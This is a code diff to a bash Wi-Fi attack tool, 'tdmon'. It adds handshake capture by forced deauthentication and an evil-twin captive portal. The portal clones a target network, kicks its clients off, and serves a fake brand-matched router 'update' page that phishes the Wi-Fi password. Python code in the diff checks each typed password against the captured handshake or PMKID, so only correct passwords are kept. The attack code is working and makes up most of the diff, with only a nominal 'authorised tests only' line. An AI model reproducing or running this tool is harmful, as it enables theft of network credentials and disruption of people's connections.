@@ -93,12 +93,12 @@ ${BOLD}WHAT IT DOES (Scan & attack, step by step)${RESET}
        4) Evil twin       - clones the target's SSID on your single card,
                             deauths its clients toward the clone, and shows a
                             fake "router update" page that asks for the Wi-Fi
-                            password. The page mimics the router brand it can
-                            fingerprint (TP-Link/Jio/Airtel/BSNL/Huawei/ZTE)
-                            and opens at that brand's login host, then falls
-                            back to TP-Link. Needs dnsmasq + python3. Harassed
-                            clients sometimes type the real password in.
-                            For authorised tests only.
+                            password (verifying guesses against a captured
+                            handshake/PMKID when available, rejecting typos).
+                            The page mimics the router brand it can fingerprint
+                            (TP-Link/Jio/Airtel/BSNL/Huawei/ZTE) and opens at
+                            that brand's login host, then falls back to TP-Link.
+                            Needs dnsmasq + python3. For authorised tests only.
   5. ${BOLD}Deauth target${RESET} - you choose who gets kicked:
        - Blanket: broadcast deauth to the whole network (all devices).
        - Specific device: tdmon scans for connected clients, lists them,
@@ -118,7 +118,8 @@ ${BOLD}FILES IT WRITES (in /root/)${RESET}
   handshake_<net>_<time>.cap        raw captured handshake
   tdmon_<net>_<time>.hc22000        hashcat-ready file (export it anywhere)
   tdmon_hashcat_<net>.txt           hashcat result, if cracked locally
-  evil_twin_creds_<net>_<time>.tsv  passwords typed into the evil-twin portal
+  evil_twin_<net>_<time>.tsv        verified password(s) harvested by the twin
+  evil_twin_wrong_<net>_<time>.tsv  rejected wrong guesses (when verification is on)
   (when a capture succeeds you can type your own name for it;
    press ENTER to keep the automatic name shown above.)
 
@@ -143,19 +144,9 @@ ${BOLD}LEGAL${RESET}
 EOF
 }
 
-case "${1:-}" in
-  -h|--help) show_help; exit 0 ;;
-  -V|--version) printf 'tdmon %s\n' "$TDMON_VERSION"; exit 0 ;;
-esac
-
-# --banner N  forces a specific startup banner (1..6); otherwise random.
-if [[ "${1:-}" == "--banner" && "${2:-}" =~ ^[1-6]$ ]]; then
-  export TDMON_BANNER="$2"; shift 2
-fi
-
-WORK="$(mktemp -d /tmp/tdmon.XXXXXX)"
-SCAN_PREFIX="$WORK/scan"
-CAP_PREFIX="$WORK/handshake"
+WORK=""
+SCAN_PREFIX=""
+CAP_PREFIX=""
 WORDLIST="/usr/share/wordlists/rockyou.txt"
 
 MON=""           # monitor interface name, once started
@@ -166,12 +157,13 @@ KILLED_SERVICES=0
 SCAN_STOP=0
 DEAUTH_STOP=0
 TARGET_CLIENT=""   # empty = blanket/broadcast deauth; otherwise a client MAC
-T_BSSID=""; T_CH=""; T_ESSID=""; T_CL=""
+T_BSSID=""; T_CH=""; T_ESSID=""; T_CL=""; CAP_BSSID=""
 T_VENDOR=""; T_BRAND=""; T_MODEL=""   # router fingerprint for the fake portal
 
 # Evil twin (single card) runtime state
 ET_AP_PID=""; ET_DNS_PID=""; ET_WEB_PID=""; ET_DEAUTH_PID=""
-ET_IFACE=""; ET_CREDS=""; ET_STOPFLAG=""
+ET_IFACE=""; ET_CREDS=""; ET_WRONG=""; ET_STOPFLAG=""
+ET_VERIFY_HC=""; ET_VERIFY_CAP=""
 ET_AP_ADDR="192.168.66.1"
 
 # ----------------------------------------------------------------------------
@@ -190,14 +182,27 @@ CFG_BELL=0            # 1 = beep on success
 CFG_LOOT=0            # 1 = save each target's files into /root/tdmon-loot/<net>/
 CFG_EXPLAIN=0         # 1 = print short "why this matters" teaching notes
 
+init_paths() {
+  WORK="${1:-$(mktemp -d /tmp/tdmon.XXXXXX)}"
+  SCAN_PREFIX="$WORK/scan"
+  CAP_PREFIX="$WORK/handshake"
+  CONFIG_DIR="${HOME:-/root}/.config/tdmon"
+  CONFIG_FILE="$CONFIG_DIR/config"
+  WORDLISTS_FILE="$CONFIG_DIR/wordlists.list"
+}
+
 load_config() {
   mkdir -p "$CONFIG_DIR" 2>/dev/null
   if [[ -f "$CONFIG_FILE" ]]; then
     local k v
-    while IFS='=' read -r k v; do
+    while IFS='=' read -r k v || [[ -n "${k:-}" ]]; do
       case "$k" in
-        CFG_WORDLIST|CFG_BANNER|CFG_DEAUTH|CFG_TIMEOUT|CFG_BELL|CFG_LOOT|CFG_EXPLAIN)
-          printf -v "$k" '%s' "$v" ;;
+        CFG_WORDLIST) [[ -n "$v" ]] && CFG_WORDLIST="$v" ;;
+        CFG_BANNER)   [[ "$v" =~ ^[0-6]$ ]] && CFG_BANNER="$v" ;;
+        CFG_DEAUTH)   [[ "$v" == ask || "$v" == blanket ]] && CFG_DEAUTH="$v" ;;
+        CFG_TIMEOUT)  [[ "$v" =~ ^[0-9]+$ ]] && CFG_TIMEOUT="$v" ;;
+        CFG_BELL|CFG_LOOT|CFG_EXPLAIN)
+                      [[ "$v" == 0 || "$v" == 1 ]] && printf -v "$k" '%s' "$v" ;;
       esac
     done < "$CONFIG_FILE"
   fi
@@ -223,17 +228,41 @@ custom_wordlists() {
   local p; while IFS= read -r p; do [[ -n "$p" && -f "$p" ]] && printf '%s\n' "$p"; done < "$WORDLISTS_FILE"
 }
 
+# where to save outputs when a target BSSID may or may not be known
+output_dir() {
+  if [[ "$CFG_LOOT" == 1 && -n "${T_BSSID:-}" ]]; then
+    loot_dir
+  else
+    printf '%s' "${TDMON_OUT_BASE:-/root}"
+  fi
+}
+
+# Populate T_BSSID and T_ESSID from the first WPA*01/02 line in a .hc22000 file.
+hc22000_target_meta() {
+  local f="$1" line="" mac="" hex_essid="" decoded=""
+  [[ -s "$f" ]] || return 0
+  line="$(grep -m1 '^WPA\*0[12]\*' "$f" 2>/dev/null || true)"
+  [[ -n "$line" ]] || return 0
+  IFS='*' read -r _ _ _ mac _ hex_essid _ <<<"$line"
+  if [[ "$mac" =~ ^[0-9a-fA-F]{12}$ ]]; then
+    mac="${mac^^}"
+    T_BSSID="${mac:0:2}:${mac:2:2}:${mac:4:2}:${mac:6:2}:${mac:8:2}:${mac:10:2}"
+  fi
+  if [[ "$hex_essid" =~ ^([0-9a-fA-F]{2})+$ ]] && command -v python3 >/dev/null 2>&1; then
+    decoded="$(python3 -c 'import sys; print(bytes.fromhex(sys.argv[1]).decode("utf-8","replace"))' "$hex_essid" 2>/dev/null || true)"
+    [[ -n "$decoded" ]] && T_ESSID="$decoded"
+  fi
+}
+
 # where to save a target's loot (honours the Loot-folders setting); echoes dir
 loot_dir() {
-  local d="/root"
+  local d="${TDMON_OUT_BASE:-/root}"
   if [[ "$CFG_LOOT" == 1 ]]; then
-    d="/root/tdmon-loot/${T_ESSID//[^A-Za-z0-9_-]/_}_${T_BSSID//:/}"
+    d="${TDMON_LOOT_BASE:-/root/tdmon-loot}/${T_ESSID//[^A-Za-z0-9_-]/_}_${T_BSSID//:/}"
     mkdir -p "$d" 2>/dev/null
   fi
   printf '%s' "$d"
 }
-
-load_config
 
 # ----------------------------------------------------------------------------
 # Helpers
@@ -439,7 +468,7 @@ pick_deauth_target() {
   local sel
   while true; do
     printf '  %sPick a victim%s (0-%d): ' "$BOLD" "$RESET" "${#CMAC[@]}"
-    read -r sel
+    read -r sel || { echo; warn "No input available — defaulting to blanket."; TARGET_CLIENT=""; return; }
     [[ "$sel" =~ ^[0-9]+$ ]] && (( sel>=0 && sel<=${#CMAC[@]} )) && break
     warn "Enter a number between 0 and ${#CMAC[@]}."
   done
@@ -473,10 +502,8 @@ cleanup() {
       || service network-manager restart >/dev/null 2>&1 || true
   fi
   ok "The mundu is folded, the mask is off. Your Wi-Fi returns in a few seconds, innocent as ever."
-  [[ -n "${KEEP_WORK:-}" ]] || rm -rf "$WORK"
+  [[ -n "${KEEP_WORK:-}" || -z "${WORK:-}" ]] || rm -rf "$WORK"
 }
-trap cleanup EXIT
-trap 'exit 130' INT TERM
 
 RADIO_READY=0
 
@@ -496,7 +523,7 @@ suite_missing() {
 offer_install() {
   printf '      %sInstall %s now?%s  (sudo apt install %s)  [Y/n]: ' \
     "$BOLD" "$2" "$RESET" "$1"
-  local a; read -r a
+  local a=""; read -r a || a="n"
   [[ "$a" =~ ^[Nn] ]] && { warn "Skipped $1 — you can install it later with: sudo apt install $1"; return 1; }
   info "Running apt-get install $1 ... (needs internet)"
   apt-get update -y >/dev/null 2>&1
@@ -524,13 +551,14 @@ setup_radio() {
   else
     say "Which wireless interface do you want to use?"
     select pick in "${IFACES[@]}"; do [[ -n "$pick" ]] && { BASE_IFACE="$pick"; break; }; done
+    [[ -n "$BASE_IFACE" ]] || { err "No wireless interface selected."; return 1; }
   fi
 
   CHK_FAIL=0
   logo
   printf '%s  Casing the joint before the heist%s — checking your gear:%s\n\n' "$BOLD" "$RESET" "$RESET"
   step "Root privileges"
-  (( EUID == 0 )) && pass "running as root" || fail "need root"
+  if (( EUID == 0 )); then pass "running as root"; else fail "need root"; fi
   step "aircrack-ng toolkit"
   local MISS; MISS="$(suite_missing)"
   if [[ -n "$MISS" ]]; then
@@ -583,14 +611,10 @@ setup_radio() {
   fi
   ok "All systems go. Deauth + capture are armed and ready."
   printf '  %sPress ENTER to start casing the neighbourhood...%s ' "$DIM" "$RESET"
-  read -r _
+  read -r _ || true
   RADIO_READY=1
 }
 
-if [[ $EUID -ne 0 ]]; then
-  err "A thief needs keys to the house. Re-run with root:  sudo $0"
-  exit 1
-fi
 # ----------------------------------------------------------------------------
 # Scan / target arrays + parsing
 # ----------------------------------------------------------------------------
@@ -611,19 +635,20 @@ parse_csv() {   # emit one TAB-separated row per AP (no array writes here)
       order[++n]=bssid
     }
     section==2 { assoc=trim($6); if (assoc ~ /:/) clients[assoc]++ }
-    END{ for (i=1;i<=n;i++){ b=order[i]
-      printf "%s\t%s\t%s\t%s\t%s\t%d\n", b, ap_ch[b], ap_pwr[b], ap_enc[b], ap_essid[b], clients[b]+0 } }
+    END{ for (i=1;i<=n;i++){ b=order[i]; p=ap_pwr[b]
+      sk = (p ~ /^-?[0-9]+$/ && p != -1) ? p+0 : -999
+      printf "%d\x1f%s\x1f%s\x1f%s\x1f%s\x1f%d\x1f%s\n", sk, b, ap_ch[b], p, ap_enc[b], clients[b]+0, ap_essid[b] } }
   ' "$csv"
 }
 
 load_sorted() {   # RESET then fill the arrays (reset must be in THIS shell)
   B_BSSID=(); B_CH=(); B_PWR=(); B_ENC=(); B_ESSID=(); B_CLIENTS=()
-  local b ch pwr enc essid cl
-  while IFS=$'\t' read -r b ch pwr enc essid cl; do
+  local _sk b ch pwr enc cl essid
+  while IFS=$'\x1f' read -r _sk b ch pwr enc cl essid; do
     [[ -z "$b" ]] && continue
     B_BSSID+=("$b"); B_CH+=("$ch"); B_PWR+=("$pwr")
     B_ENC+=("$enc"); B_ESSID+=("$essid"); B_CLIENTS+=("$cl")
-  done < <(parse_csv | sort -t$'\t' -k3 -nr)
+  done < <(parse_csv | sort -t$'\x1f' -k1 -nr)
 }
 
 render_table() {   # $1 = status label, $2 = phase (scan|pick)
@@ -684,7 +709,7 @@ select_target() {
     render_table "nothing found" pick
     warn "Empty street — no networks seen."
     printf '  %sr%s = scan again,  %sq%s = quit: ' "$BOLD" "$RESET" "$BOLD" "$RESET"
-    local a; read -r a
+    local a=""; read -r a || return 2
     [[ "$a" =~ ^[Qq] ]] && return 2 || return 1
   fi
   render_table "scan complete" pick
@@ -693,7 +718,7 @@ select_target() {
   while true; do
     printf '  %sPoint at your mark%s (1-%d),  %sr%s=rescan,  %sq%s=quit: ' \
       "$BOLD" "$RESET" "${#B_BSSID[@]}" "$BOLD" "$RESET" "$BOLD" "$RESET"
-    read -r c
+    read -r c || return 2
     case "$c" in
       q|Q) return 2 ;;
       r|R) return 1 ;;
@@ -733,7 +758,7 @@ deauth_round() {
   if [[ -n "$TARGET_CLIENT" ]]; then
     out="$(aireplay-ng --deauth 6 -a "$T_BSSID" -c "$TARGET_CLIENT" "$MON" 2>&1)"
   else
-    local -a cl; mapfile -t cl < <(target_clients)
+    local -a cl=(); mapfile -t cl < <(target_clients)
     for c in "${cl[@]}"; do
       [[ -z "$c" ]] && continue
       out+="$(aireplay-ng --deauth 3 -a "$T_BSSID" -c "$c" "$MON" 2>&1)"$'\n'
@@ -820,7 +845,8 @@ report_pmf() {
 start_capture() {
   info "Locking the card to channel $T_CH and starting the capture"
   printf '%s      airodump-ng -c %s --bssid %s -w <cap> (pcap+csv)%s\n' "$DIM" "$T_CH" "$T_BSSID" "$RESET"
-  rm -f "${CAP_PREFIX}"-*.cap "${CAP_PREFIX}"-*.csv 2>/dev/null
+  rm -f "${CAP_PREFIX}"-*.cap "${CAP_PREFIX}"-*.csv "$WORK/live.hc22000" 2>/dev/null
+  CAP_BSSID="$T_BSSID"
   airodump-ng -c "$T_CH" --bssid "$T_BSSID" -w "$CAP_PREFIX" \
               --output-format pcap,csv "$MON" </dev/null >/dev/null 2>&1 &
   CAP_PID=$!
@@ -840,7 +866,7 @@ do_deauth_only() {
   local pmf; pmf="$(pmf_status)"
   echo; report_pmf "$pmf"; local blocked=$?
   if (( blocked )); then
-    printf '  Fire anyway (to prove it gets ignored)? [y/N]: '; local g; read -r g
+    printf '  Fire anyway (to prove it gets ignored)? [y/N]: '; local g=""; read -r g || g=""
     [[ "$g" =~ ^[Yy] ]] || { stop_capture; sleep 1; return; }
   fi
 
@@ -893,7 +919,7 @@ do_capture_crack() {
   if (( blocked )); then
     say "  ${GREY}You can still catch a handshake if a device reconnects on its own,${RESET}"
     say "  ${GREY}but deauth won't speed it up here.${RESET}"
-    printf '  Keep listening anyway? [y/N]: '; local g; read -r g
+    printf '  Keep listening anyway? [y/N]: '; local g=""; read -r g || g=""
     [[ "$g" =~ ^[Yy] ]] || { stop_capture; sleep 1; return; }
   fi
 
@@ -986,8 +1012,9 @@ do_pmkid() {
   [[ -s "$bpf" ]] || { err "Couldn't compile the target filter."; sleep 1; return; }
 
   info "Launching hcxdumptool on channel $T_CH ${GREY}(it takes over the card)${RESET}"
-  printf '%s      hcxdumptool -i %s -c %sa --bpf=<target> -w pmkid.pcapng%s\n' "$DIM" "$MON" "$T_CH" "$RESET"
-  hcxdumptool -i "$MON" -c "${T_CH}a" --bpf="$bpf" -w "$pcap" --rds=0 </dev/null >"$hlog" 2>&1 &
+  local band="a"; (( T_CH > 14 )) && band="b"
+  printf '%s      hcxdumptool -i %s -c %s%s --bpf=<target> -w pmkid.pcapng%s\n' "$DIM" "$MON" "$T_CH" "$band" "$RESET"
+  hcxdumptool -i "$MON" -c "${T_CH}${band}" --bpf="$bpf" -w "$pcap" --rds=0 </dev/null >"$hlog" 2>&1 &
   CAP_PID=$!
   sleep 3
 
@@ -1132,7 +1159,9 @@ json_field() {   # $1 = key, $2 = one-line JSON
 wps_fingerprint() {
   WPS_MANUF=""; WPS_MODEL=""; WPS_MODELNO=""; WPS_DEVICE=""
   local cap="" line
-  cap="$(ls -t "$WORK"/handshake-*.cap "$WORK"/wpsfp-*.cap 2>/dev/null | head -n1)"
+  if [[ "${CAP_BSSID:-}" == "$T_BSSID" ]]; then
+    cap="$(ls -t "$WORK"/handshake-*.cap 2>/dev/null | head -n1)"
+  fi
   if [[ -z "$cap" && -n "${MON:-}" && "$T_CH" =~ ^[0-9]+$ ]]; then
     info "Fingerprinting the router (WPS/beacon capture, ~10s)..."
     rm -f "$WORK"/wpsfp-*.cap 2>/dev/null
@@ -1210,7 +1239,7 @@ brand_host() {
 et_deauth_loop() {
   trap 'exit 0' INT TERM
   local out c round=0
-  local -a cl
+  local -a cl=()
   while [[ ! -f "$ET_STOPFLAG" ]]; do
     round=$((round+1)); printf '%s\n' "$round" > "$WORK/et.rounds"
     out=""
@@ -1240,7 +1269,71 @@ et_teardown() {
   ET_IFACE=""
 }
 
+# Collect existing .hc22000 lines matching $T_BSSID into $1. Returns 0 if non-empty.
+et_find_verify_hc() {
+  local dst="$1" mac="${T_BSSID//:/}" f
+  mac="${mac,,}"
+  : > "$dst"
+  if [[ "${CAP_BSSID:-}" == "$T_BSSID" ]]; then
+    if [[ -s "$WORK/live.hc22000" ]]; then
+      grep -iE "^WPA\*0[12]\*[^*]*\*${mac}\*" "$WORK/live.hc22000" >> "$dst" 2>/dev/null || true
+    elif [[ -f "${CAP_PREFIX}-01.cap" ]] && command -v hcxpcapngtool >/dev/null 2>&1; then
+      hcxpcapngtool -o "$WORK/live.hc22000" "${CAP_PREFIX}-01.cap" >/dev/null 2>&1 || true
+      [[ -s "$WORK/live.hc22000" ]] && grep -iE "^WPA\*0[12]\*[^*]*\*${mac}\*" "$WORK/live.hc22000" >> "$dst" 2>/dev/null || true
+    fi
+  fi
+  if [[ ! -s "$dst" ]]; then
+    for f in "$(loot_dir)"/*.hc22000 /root/*.hc22000 /root/tdmon-loot/*/*.hc22000; do
+      [[ -s "$f" ]] || continue
+      grep -iE "^WPA\*0[12]\*[^*]*\*${mac}\*" "$f" >> "$dst" 2>/dev/null || true
+      [[ -s "$dst" ]] && break
+    done
+  fi
+  [[ -s "$dst" ]]
+}
+
+# Quick capture + deauth (max 45s) to get verification material before Evil Twin.
+et_capture_verify() {
+  local dst="$1"
+  ET_VERIFY_CAP=""
+  iw dev "$MON" set channel "$T_CH" 2>/dev/null
+  start_capture
+  DEAUTH_STOP=0
+  trap 'DEAUTH_STOP=1' INT
+  local start got=0 round=0 out="" acks=""
+  start=$(date +%s)
+  while (( DEAUTH_STOP == 0 )); do
+    round=$((round+1))
+    out="$(deauth_round)"
+    acks="$(last_acks "$out")"; [[ -z "$acks" ]] && acks="(no ack)"
+    if handshake_found; then got=1; break; fi
+    logo
+    ok "PRE-TWIN HANDSHAKE CAPTURE  —  $T_ESSID"
+    printf '      Channel : %s   Round: %d   Last ACK: %s\n' "$T_CH" "$round" "$acks"
+    printf '      Elapsed : %ss / 45s   %s(Ctrl+C to stop early)%s\n' "$(( $(date +%s) - start ))" "$GREY" "$RESET"
+    (( $(date +%s) - start >= 45 )) && break
+    sleep 1
+  done
+  trap 'exit 130' INT
+  if (( got )); then
+    info "Handshake caught — grabbing full exchange..."
+    sleep 3
+    hs_crackable || true
+  fi
+  stop_capture
+  if (( got )) && [[ -s "$WORK/live.hc22000" ]]; then
+    cp "$WORK/live.hc22000" "$dst" 2>/dev/null
+    return 0
+  elif (( got )) && [[ -f "$CAPFILE" ]]; then
+    cp "$CAPFILE" "$WORK/et_verify.cap" 2>/dev/null
+    ET_VERIFY_CAP="$WORK/et_verify.cap"
+    return 0
+  fi
+  return 1
+}
+
 do_evil_twin() {
+  TARGET_CLIENT=""
   logo
   printf '%s' "$RED$BOLD"
   cat <<'BOX'
@@ -1255,7 +1348,7 @@ BOX
   say "  ${GREY}Single radio: beaconing and deauth share the card, so luring can be slow.${RESET}"
   echo
   printf '  Type %sYES%s to arm the twin: ' "$BOLD" "$RESET"
-  local c; read -r c
+  local c=""; read -r c || return
   [[ "$c" == YES ]] || { warn "Wise choice. Back to the menu."; sleep 1; return; }
 
   # --- prerequisites --------------------------------------------------------
@@ -1275,8 +1368,37 @@ BOX
 
   [[ "$T_CH" =~ ^[0-9]+$ ]] || { err "Odd channel '$T_CH' — can't lock the twin. Back to menu."; sleep 1; return; }
   if [[ "$T_ESSID" == "<hidden>" ]]; then
-    printf '  Hidden SSID — name to clone: '; read -r T_ESSID
+    printf '  Hidden SSID — name to clone: '; read -r T_ESSID || return
     [[ -z "$T_ESSID" ]] && { warn "No name, no twin."; sleep 1; return; }
+  fi
+
+  ET_VERIFY_HC="$WORK/et_verify.hc22000"
+  ET_VERIFY_CAP=""
+  rm -f "$ET_VERIFY_HC" "$WORK/et_verify.cap" 2>/dev/null
+  if et_find_verify_hc "$ET_VERIFY_HC"; then
+    ok "Found existing handshake/PMKID — portal passwords will be verified."
+  else
+    ET_VERIFY_HC=""
+    echo
+    say "  ${BOLD}Password verification:${RESET}"
+    printf '    %s1%s) Capture handshake first  %s(recommended — rejects wrong guesses)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
+    printf '    %s2%s) Skip verification        %s(log whatever the user types)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
+    local vm=""
+    while true; do
+      printf '  %sChoose 1 or 2:%s ' "$BOLD" "$RESET"; read -r vm || return
+      [[ "$vm" == 1 || "$vm" == 2 ]] && break
+      warn "1 or 2."
+    done
+    if [[ "$vm" == 1 ]]; then
+      if et_capture_verify "$WORK/et_verify.hc22000"; then
+        [[ -s "$WORK/et_verify.hc22000" ]] && ET_VERIFY_HC="$WORK/et_verify.hc22000"
+        ok "Verification material secured — portal will reject wrong passwords."
+      else
+        warn "Couldn't capture a handshake in 45s."
+        printf '  Continue without verification? [y/N]: '; local cont=""; read -r cont || return
+        [[ "$cont" =~ ^[Yy] ]] || return
+      fi
+    fi
   fi
 
   info "Sizing up the modem so the login page matches..."
@@ -1288,8 +1410,9 @@ BOX
   fi
 
   ET_CREDS="$WORK/evil_twin_creds.tsv"
+  ET_WRONG="$WORK/evil_twin_wrong.tsv"
   ET_STOPFLAG="$WORK/et.stop"
-  rm -f "$ET_CREDS" "$ET_STOPFLAG" "$WORK/et_deauth.log" "$WORK/et.rounds" \
+  rm -f "$ET_CREDS" "$ET_WRONG" "$ET_STOPFLAG" "$WORK/et_deauth.log" "$WORK/et.rounds" \
         "$WORK/airbase.log" "$WORK/et.leases" "$WORK/dnsmasq.log" "$WORK/portal.log" 2>/dev/null
 
   # --- the fake AP ----------------------------------------------------------
@@ -1305,6 +1428,7 @@ BOX
   if ! kill -0 "$ET_AP_PID" 2>/dev/null; then
     err "airbase-ng died before the twin was up. Last words:"
     printf '%s' "$DIM"; tail -n 8 "$WORK/airbase.log" | sed 's/^/      /'; printf '%s\n' "$RESET"
+    ET_AP_PID=""
     sleep 2; return
   fi
   ET_IFACE="$(ip -o link show 2>/dev/null | awk -F': ' '$2 ~ /^at[0-9]+$/ {print $2; exit}')"
@@ -1350,16 +1474,94 @@ EOF
   # --- the harvest portal (generated in WORK, keeps tdmon a single file) ----
   cat > "$WORK/portal.py" <<'PYEOF'
 #!/usr/bin/env python3
-import sys, html, datetime, urllib.parse
+import sys, os, html, datetime, urllib.parse, hashlib, hmac, subprocess
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from string import Template
 
-BIND = sys.argv[1] if len(sys.argv) > 1 else "192.168.66.1"
-PORT = int(sys.argv[2]) if len(sys.argv) > 2 else 80
-LOG  = sys.argv[3] if len(sys.argv) > 3 else "/tmp/creds.tsv"
-SSID = sys.argv[4] if len(sys.argv) > 4 else "WiFi"
-BRAND = (sys.argv[5] if len(sys.argv) > 5 else "tplink").strip().lower()
-MODEL = (sys.argv[6] if len(sys.argv) > 6 else "").strip()
+BIND       = sys.argv[1] if len(sys.argv) > 1 else "192.168.66.1"
+PORT       = int(sys.argv[2]) if len(sys.argv) > 2 else 80
+LOG        = sys.argv[3] if len(sys.argv) > 3 else "/tmp/creds.tsv"
+SSID       = sys.argv[4] if len(sys.argv) > 4 else "WiFi"
+BRAND      = (sys.argv[5] if len(sys.argv) > 5 else "tplink").strip().lower()
+MODEL      = (sys.argv[6] if len(sys.argv) > 6 else "").strip()
+VERIFY_HC  = (sys.argv[7] if len(sys.argv) > 7 else "").strip()
+VERIFY_CAP = (sys.argv[8] if len(sys.argv) > 8 else "").strip()
+BSSID      = (sys.argv[9] if len(sys.argv) > 9 else "").strip()
+WRONG_LOG  = (sys.argv[10] if len(sys.argv) > 10 else "").strip()
+
+def _prf384(pmk, label, data):
+    out = b""
+    i = 0
+    while len(out) < 48:
+        out += hmac.new(pmk, label + b"\x00" + data + bytes([i]), hashlib.sha1).digest()
+        i += 1
+    return out[:48]
+
+def verify_hc_line(pw, line):
+    parts = line.strip().split("*")
+    if len(parts) < 6 or parts[0] != "WPA":
+        return None
+    kind = parts[1]
+    try:
+        target_mic = bytes.fromhex(parts[2])
+        mac_ap     = bytes.fromhex(parts[3])
+        mac_sta    = bytes.fromhex(parts[4])
+        essid      = bytes.fromhex(parts[5])
+    except ValueError:
+        return None
+    pmk = hashlib.pbkdf2_hmac("sha1", pw.encode("utf-8"), essid, 4096, 32)
+    if kind == "01":
+        pmkid = hmac.new(pmk, b"PMK Name" + mac_ap + mac_sta, hashlib.sha1).digest()[:16]
+        return pmkid == target_mic
+    if kind == "02" and len(parts) >= 8:
+        try:
+            anonce = bytes.fromhex(parts[6])
+            eapol  = bytes.fromhex(parts[7])
+        except ValueError:
+            return None
+        if len(eapol) < 97:
+            return None
+        snonce = eapol[17:49]
+        key_info = int.from_bytes(eapol[5:7], "big")
+        key_ver = key_info & 0x07
+        if key_ver not in (1, 2):
+            return None
+        data = min(mac_ap, mac_sta) + max(mac_ap, mac_sta) + min(anonce, snonce) + max(anonce, snonce)
+        kck = _prf384(pmk, b"Pairwise key expansion", data)[:16]
+        eapol_zero = eapol[:81] + (b"\x00" * 16) + eapol[97:]
+        algo = hashlib.md5 if key_ver == 1 else hashlib.sha1
+        mic = hmac.new(kck, eapol_zero, algo).digest()[:16]
+        return mic == target_mic
+    return None
+
+def verify_password(pw):
+    if not (VERIFY_HC or VERIFY_CAP):
+        return True
+    pw_bytes = pw.encode("utf-8")
+    if not (8 <= len(pw_bytes) <= 63):
+        return False
+    undecided = False
+    if VERIFY_HC and os.path.isfile(VERIFY_HC):
+        with open(VERIFY_HC, "r", encoding="utf-8", errors="ignore") as fh:
+            for line in fh:
+                if not line.startswith("WPA*"):
+                    continue
+                res = verify_hc_line(pw, line)
+                if res is True:
+                    return True
+                if res is None:
+                    undecided = True
+    if VERIFY_CAP and BSSID and os.path.isfile(VERIFY_CAP) and (undecided or not VERIFY_HC):
+        try:
+            r = subprocess.run(
+                ["aircrack-ng", "-w", "-", "-b", BSSID, VERIFY_CAP],
+                input=pw + "\n", capture_output=True, text=True, timeout=15
+            )
+            if "KEY FOUND" in r.stdout:
+                return True
+        except Exception:
+            pass
+    return False
 
 BRANDS = {
   "jio": dict(host="jiofiber.lan", label="JioFiber", mark="Jio", tag="JioFiber router",
@@ -1427,12 +1629,15 @@ CSS = Template("""
   input:focus{border-color:$accent;box-shadow:0 0 0 3px rgba(0,0,0,.08)}
   button{width:100%;margin-top:16px;padding:13px;border:0;border-radius:10px;cursor:pointer;
          background:linear-gradient(180deg,$accent,$accent2);color:#fff;font-size:15px;font-weight:700}
+  .err{margin:0 0 14px;padding:10px 12px;border-radius:8px;font-size:13px;
+       background:rgba(220,38,38,.12);border:1px solid rgba(220,38,38,.35);color:#e11d48}
   .foot{margin-top:16px;font-size:11px;color:$muted;text-align:center}
 """)
 
-def render(ok=False):
+def render(ok=False, err=""):
     css = CSS.substitute(**B)
     model = f'<div class="model">{html.escape(MODEL)}</div>' if MODEL else ""
+    err_box = f'<div class="err">{html.escape(err)}</div>' if err else ""
     if ok:
         body = f"""<h1>Connection restored</h1>
   <p>The password for <span class="ssid">{html.escape(SSID)}</span> was verified.
@@ -1443,7 +1648,7 @@ def render(ok=False):
         body = f"""<h1>{html.escape(B['heading'])}</h1>
   <p>Your {html.escape(B['label'])} router needs to verify the Wi-Fi password for
      <span class="ssid">{html.escape(SSID)}</span> before devices can reconnect.</p>
-  {model}
+  {model}{err_box}
   <form method="post" action="/login" autocomplete="off">
     <label for="p">{html.escape(B['field'])}</label>
     <input id="p" name="wifi_password" type="password" placeholder="Enter {html.escape(B['field'])}" required autofocus>
@@ -1504,27 +1709,35 @@ class Handler(BaseHTTPRequestHandler):
             length = int(self.headers.get("Content-Length") or 0)
         except ValueError:
             length = 0
-        raw = self.rfile.read(min(length, 8192)).decode("utf-8", "replace")
+        raw = self.rfile.read(max(0, min(length, 8192))).decode("utf-8", "replace")
         form = urllib.parse.parse_qs(raw)
         pw = (form.get("wifi_password") or form.get("password") or [""])[0]
         if pw:
-            with open(LOG, "a", encoding="utf-8") as fh:
-                fh.write("\t".join([
-                    datetime.datetime.now().isoformat(timespec="seconds"),
-                    self.client_address[0],
-                    pw.replace("\t", " ").replace("\n", " ").strip(),
-                    (self.headers.get("User-Agent") or "").replace("\t", " ").replace("\n", " "),
-                ]) + "\n")
-            self._send(200, render(True))
+            row = "\t".join([
+                datetime.datetime.now().isoformat(timespec="seconds"),
+                self.client_address[0],
+                pw.replace("\t", " ").replace("\n", " ").strip(),
+                (self.headers.get("User-Agent") or "").replace("\t", " ").replace("\n", " "),
+            ]) + "\n"
+            if verify_password(pw):
+                with open(LOG, "a", encoding="utf-8") as fh:
+                    fh.write(row)
+                self._send(200, render(True))
+            else:
+                if WRONG_LOG:
+                    with open(WRONG_LOG, "a", encoding="utf-8") as fh:
+                        fh.write(row)
+                self._send(200, render(False, "Incorrect Wi-Fi password. Please check and try again."))
         else:
-            self._send(400, render(False))
+            self._send(400, render(False, "Please enter your Wi-Fi password."))
 
 if __name__ == "__main__":
     ThreadingHTTPServer((BIND, PORT), Handler).serve_forever()
 PYEOF
 
   python3 -u "$WORK/portal.py" "$ET_AP_ADDR" 80 "$ET_CREDS" "$T_ESSID" \
-          "$T_BRAND" "$T_MODEL" </dev/null >"$WORK/portal.log" 2>&1 &
+          "$T_BRAND" "$T_MODEL" "$ET_VERIFY_HC" "$ET_VERIFY_CAP" "$T_BSSID" "$ET_WRONG" \
+          </dev/null >"$WORK/portal.log" 2>&1 &
   ET_WEB_PID=$!
   sleep 1
   if ! kill -0 "$ET_WEB_PID" 2>/dev/null; then
@@ -1554,6 +1767,11 @@ PYEOF
     acks="$(grep -oE '\[ *[0-9]+ *\| *[0-9]+ ACKs\]' "$WORK/et_deauth.log" 2>/dev/null | tail -n1)"
     [[ -z "$acks" ]] && acks="(no ack yet)"
 
+    local wrong=0
+    [[ -s "$ET_WRONG" ]] && wrong="$(awk -F'\t' 'NF{n++} END{print n+0}' "$ET_WRONG")"
+    local vmode="OFF (unverified — accepts any entry)"
+    [[ -n "$ET_VERIFY_HC$ET_VERIFY_CAP" ]] && vmode="ON (rejects wrong passwords)"
+
     logo
